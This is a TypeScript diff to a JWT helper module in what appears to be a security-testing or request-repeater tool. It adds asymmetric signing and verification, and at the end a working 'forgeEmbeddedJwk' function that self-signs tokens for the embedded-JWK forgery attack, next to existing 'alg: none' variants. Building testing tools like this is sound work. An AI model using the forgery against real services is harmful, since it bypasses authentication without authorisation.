@@ -1,6 +1,11 @@
 import { base64Decode, base64Encode, utf8Decode, utf8Encode } from './bytes';
 
-export type JwtSignAlg = 'HS256' | 'HS384' | 'HS512' | 'none' | 'keep';
+export type HmacAlg = 'HS256' | 'HS384' | 'HS512';
+export type AsymmetricAlg =
+  | 'RS256' | 'RS384' | 'RS512'
+  | 'PS256' | 'PS384' | 'PS512'
+  | 'ES256' | 'ES384' | 'ES512';
+export type JwtSignAlg = HmacAlg | AsymmetricAlg | 'none' | 'keep';
 export type NoneAlgVariant = 'none' | 'None' | 'NONE';
 
 export type JwtInjectTarget =
@@ -155,6 +160,61 @@ export async function verifyJwtHmac(token: string, secret: string, secretIsBase6
   return crypto.subtle.verify('HMAC', key, sigBytes, utf8Encode(`${decoded.headerRaw}.${decoded.payloadRaw}`).slice());
 }
 
+// --- Asymmetric signing/verification (RS/PS/ES) via Web Crypto. Keys are imported from PEM (PKCS8/SPKI) or JWK. ---
+const ASYM_HASH: Record<AsymmetricAlg, 'SHA-256' | 'SHA-384' | 'SHA-512'> = {
+  RS256: 'SHA-256', RS384: 'SHA-384', RS512: 'SHA-512',
+  PS256: 'SHA-256', PS384: 'SHA-384', PS512: 'SHA-512',
+  ES256: 'SHA-256', ES384: 'SHA-384', ES512: 'SHA-512',
+};
+const EC_CURVE: Record<'ES256' | 'ES384' | 'ES512', 'P-256' | 'P-384' | 'P-521'> = {
+  ES256: 'P-256', ES384: 'P-384', ES512: 'P-521',
+};
+const PSS_SALT: Record<'PS256' | 'PS384' | 'PS512', number> = { PS256: 32, PS384: 48, PS512: 64 };
+
+export function isAsymmetricAlg(alg: string): alg is AsymmetricAlg {
+  return alg in ASYM_HASH;
+}
+
+function importParams(alg: AsymmetricAlg): RsaHashedImportParams | EcKeyImportParams {
+  if (alg[0] === 'E') return { name: 'ECDSA', namedCurve: EC_CURVE[alg as 'ES256'] };
+  return { name: alg[0] === 'P' ? 'RSA-PSS' : 'RSASSA-PKCS1-v1_5', hash: ASYM_HASH[alg] };
+}
+function signParams(alg: AsymmetricAlg): AlgorithmIdentifier | RsaPssParams | EcdsaParams {
+  if (alg[0] === 'E') return { name: 'ECDSA', hash: ASYM_HASH[alg] };
+  if (alg[0] === 'P') return { name: 'RSA-PSS', saltLength: PSS_SALT[alg as 'PS256'] };
+  return 'RSASSA-PKCS1-v1_5';
+}
+
+/** DER bytes from a PEM block, ignoring its label and line breaks. */
+function pemToDer(pem: string): Uint8Array<ArrayBuffer> {
+  const body = pem.replace(/-----(BEGIN|END)[^-]+-----/g, '').replace(/\s+/g, '');
+  if (!body) throw new Error('Empty PEM body');
+  return base64Decode(body).slice();
+}
+function derToPem(der: Uint8Array, label: string): string {
+  const b64 = base64Encode(der);
+  const lines = b64.match(/.{1,64}/g) ?? [b64];
+  return `-----BEGIN ${label}-----\n${lines.join('\n')}\n-----END ${label}-----\n`;
+}
+
+async function importAsymKey(alg: AsymmetricAlg, keyText: string, usage: 'sign' | 'verify'): Promise<CryptoKey> {
+  const trimmed = keyText.trim();
+  if (!trimmed) throw new Error('Key is empty');
+  const params = importParams(alg);
+  if (trimmed[0] === '{') {
+    const jwk = JSON.parse(trimmed) as JsonWebKey;
+    return crypto.subtle.importKey('jwk', jwk, params, false, [usage]);
+  }
+  const format = usage === 'sign' ? 'pkcs8' : 'spki';
+  return crypto.subtle.importKey(format, pemToDer(trimmed), params, false, [usage]);
+}
+
+async function signAsymmetric(alg: AsymmetricAlg, input: string, keyText: string): Promise<string> {
+  const key = await importAsymKey(alg, keyText, 'sign');
+  const sig = await crypto.subtle.sign(signParams(alg), key, utf8Encode(input).slice());
+  return base64UrlEncode(new Uint8Array(sig));
+}
+
 export interface SignJwtOptions {
   header: Record<string, unknown>;
   payload: Record<string, unknown>;
@@ -162,6 +222,8 @@ export interface SignJwtOptions {
   noneVariant?: NoneAlgVariant;
   secret?: string;
   secretIsBase64?: boolean;
+  /** PEM (PKCS8) or JWK text for an asymmetric `alg`. */
+  privateKey?: string;
   existingSignature?: string;
 }
 
@@ -183,6 +245,11 @@ export async function signJwt(opts: SignJwtOptions): Promise<string> {
       throw new Error('Invalid JWT signature segment');
     }
     return `${signingInput}.${existingSig}`;
+  }
+  if (isAsymmetricAlg(opts.alg)) {
+    if (!opts.privateKey) throw new Error(`A private key is required for ${opts.alg}`);
+    const sig = await signAsymmetric(opts.alg, signingInput, opts.privateKey);
+    return `${signingInput}.${sig}`;
   }
 
   const sig = await signHmac(opts.alg, signingInput, opts.secret ?? '', Boolean(opts.secretIsBase64));
@@ -269,4 +336,48 @@ export function injectJwtIntoRequest(raw: string, token: string, target: JwtInje
   }
 
   return `${lines.join(sep)}${sep}${sep}${body}`;
+}
+
+/**
+ * Verifies a token's signature. For HMAC algs `key` is the shared secret (set `secretIsBase64`); for RS/PS/ES it is
+ * the public key as PEM (SPKI) or JWK. Throws for `alg: none`/`keep` or an unknown algorithm.
+ */
+export async function verifyJwt(token: string, key: string, secretIsBase64 = false): Promise<boolean> {
+  const dec = decodeJwt(token);
+  if (dec.alg === 'HS256' || dec.alg === 'HS384' || dec.alg === 'HS512') {
+    return verifyJwtHmac(token, key, secretIsBase64);
+  }
+  if (!isAsymmetricAlg(dec.alg)) throw new Error(`Cannot verify alg: ${dec.alg || 'none'}`);
+  const pub = await importAsymKey(dec.alg, key, 'verify');
+  const sig = base64UrlDecode(dec.signatureRaw).slice();
+  const data = utf8Encode(`${dec.headerRaw}.${dec.payloadRaw}`).slice();
+  return crypto.subtle.verify(signParams(dec.alg), pub, sig, data);
+}
+
+export interface EmbeddedJwkForgery {
+  /** Fresh RSA private key (PKCS8 PEM) to sign with (RS256); feed it back through signJwt. */
+  privateKeyPem: string;
+  /** Header to use: the original header plus the attacker's public `jwk` and `alg: RS256`. */
+  header: Record<string, unknown>;
+}
+
+/**
+ * Embedded-JWK forgery (CVE-2018-0114 class): generates a throwaway RSA key, embeds its public JWK in the header and
+ * returns the private key so the token can self-sign. A server that trusts the header `jwk` would accept it.
+ */
+export async function forgeEmbeddedJwk(
+  baseHeader: Record<string, unknown>,
+  kid = 'chromium-repeater',
+): Promise<EmbeddedJwkForgery> {
+  const pair = await crypto.subtle.generateKey(
+    { name: 'RSASSA-PKCS1-v1_5', modulusLength: 2048, publicExponent: new Uint8Array([1, 0, 1]), hash: 'SHA-256' },
+    true, ['sign', 'verify'],
+  );
+  const jwk = await crypto.subtle.exportKey('jwk', pair.publicKey);
+  const pkcs8 = await crypto.subtle.exportKey('pkcs8', pair.privateKey);
+  const header: Record<string, unknown> = {
+    ...baseHeader, alg: 'RS256', kid,
+    jwk: { kty: jwk.kty, n: jwk.n, e: jwk.e, kid },
+  };
+  return { privateKeyPem: derToPem(new Uint8Array(pkcs8), 'PRIVATE KEY'), header };
 }
